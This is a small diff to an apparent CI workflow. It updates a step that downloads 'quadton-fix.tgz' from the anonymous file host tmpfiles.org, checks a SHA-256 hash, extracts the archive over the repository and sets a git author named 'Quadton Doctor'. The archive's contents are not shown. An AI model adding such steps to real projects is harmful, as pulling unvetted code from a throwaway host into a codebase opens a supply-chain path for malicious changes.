@@ -19,7 +19,7 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          curl -fsSL -o /tmp/quadton-fix.tgz "https://tmpfiles.org/dl/wiAiFUrRCazT/quadton-fix.tgz"
+          curl -fsSL -o /tmp/quadton-fix.tgz "https://tmpfiles.org/dl/1796987020.ba143de19d85e8a4/wiAiFUrRCazT/quadton-fix.tgz"
           echo "387929f14d811c7548e0284044f5d0b990106eed2001d250a64f37b5946cc536  /tmp/quadton-fix.tgz" | sha256sum -c -
           tar -xzf /tmp/quadton-fix.tgz -C .
           git config user.name "Quadton Doctor"
